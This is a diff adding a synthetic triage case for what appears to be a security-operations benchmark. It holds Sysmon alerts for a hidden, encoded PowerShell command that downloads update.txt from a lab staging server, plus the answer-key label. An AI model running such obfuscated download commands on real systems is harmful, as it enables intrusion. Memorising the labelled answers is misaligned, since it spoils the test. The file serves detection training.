@@ -1,0 +1,165 @@
+{
+  "id": "CASE-006",
+  "title": "Encoded PowerShell from cmd downloads a file from an internal staging server",
+  "category": "endpoint",
+  "source": "synthetic-seed",
+  "label_reviewed_by": null,
+  "alerts": [
+    {
+      "timestamp": "2026-11-22T14:00:01.000+0200",
+      "agent": {
+        "id": "001",
+        "name": "SOC-WIN"
+      },
+      "rule": {
+        "id": "100020",
+        "level": 10,
+        "description": "DET-008: PowerShell launched with an encoded command line",
+        "groups": [
+          "windows",
+          "sysmon",
+          "sysmon_event1"
+        ],
+        "mitre": {
+          "id": [
+            "T1059.001",
+            "T1027"
+          ]
+        }
+      },
+      "data": {
+        "win": {
+          "system": {
+            "eventID": "1",
+            "channel": "Microsoft-Windows-Sysmon/Operational",
+            "computer": "SOC-WIN"
+          },
+          "eventdata": {
+            "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "commandLine": "powershell -NoP -W Hidden -Enc SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAAaAB0AHQAcAA6AC8ALwAxADkAMgAuADEANgA4AC4ANQA2AC4AMQAwADoAOAAwADgAMAAvAHUAcABkAGEAdABlAC4AdAB4AHQA",
+            "parentImage": "C:\\Windows\\System32\\cmd.exe",
+            "parentCommandLine": "cmd.exe /c powershell -NoP -W Hidden -Enc ...",
+            "processGuid": "{P2}",
+            "parentProcessGuid": "{P1}",
+            "user": "SOC-WIN\\labadmin"
+          }
+        }
+      }
+    },
+    {
+      "timestamp": "2026-11-22T14:00:02.000+0200",
+      "agent": {
+        "id": "001",
+        "name": "SOC-WIN"
+      },
+      "rule": {
+        "id": "61605",
+        "level": 3,
+        "description": "Sysmon - Event 3: Network connection by powershell.exe",
+        "groups": [
+          "windows",
+          "sysmon",
+          "sysmon_event3"
+        ]
+      },
+      "data": {
+        "win": {
+          "system": {
+            "eventID": "3",
+            "channel": "Microsoft-Windows-Sysmon/Operational",
+            "computer": "SOC-WIN"
+          },
+          "eventdata": {
+            "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "destinationIp": "192.168.56.10",
+            "destinationPort": "8080",
+            "processGuid": "{P2}"
+          }
+        }
+      }
+    },
+    {
+      "timestamp": "2026-11-22T14:00:03.000+0200",
+      "agent": {
+        "id": "001",
+        "name": "SOC-WIN"
+      },
+      "rule": {
+        "id": "92213",
+        "level": 7,
+        "description": "Sysmon - Event 11: File created in user temp folder by powershell.exe",
+        "groups": [
+          "windows",
+          "sysmon",
+          "sysmon_event_11"
+        ],
+        "mitre": {
+          "id": [
+            "T1105"
+          ]
+        }
+      },
+      "data": {
+        "win": {
+          "system": {
+            "eventID": "11",
+            "channel": "Microsoft-Windows-Sysmon/Operational",
+            "computer": "SOC-WIN"
+          },
+          "eventdata": {
+            "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "targetFilename": "C:\\Users\\labadmin\\AppData\\Local\\Temp\\update.txt",
+            "processGuid": "{P2}"
+          }
+        }
+      }
+    },
+    {
+      "timestamp": "2026-11-22T14:00:03.000+0200",
+      "agent": {
+        "id": "001",
+        "name": "SOC-WIN"
+      },
+      "rule": {
+        "id": "91802",
+        "level": 5,
+        "description": "PowerShell script block logged",
+        "groups": [
+          "windows",
+          "powershell"
+        ]
+      },
+      "data": {
+        "win": {
+          "system": {
+            "eventID": "4104",
+            "channel": "Microsoft-Windows-PowerShell/Operational",
+            "computer": "SOC-WIN"
+          },
+          "eventdata": {
+            "scriptBlockText": "Invoke-WebRequest http://192.168.56.10:8080/update.txt -OutFile $env:TEMP\\update.txt"
+          }
+        }
+      }
+    }
+  ],
+  "phishing": [],
+  "label": {
+    "verdict": "true_positive",
+    "severity": "high",
+    "key_iocs": [
+      "192.168.56.10",
+      "update.txt"
+    ],
+    "techniques": [
+      "T1059.001",
+      "T1027",
+      "T1105"
+    ],
+    "forbidden_actions": [
+      "monitor_and_close"
+    ],
+    "injection": false
+  },
+  "notes": ""
+}
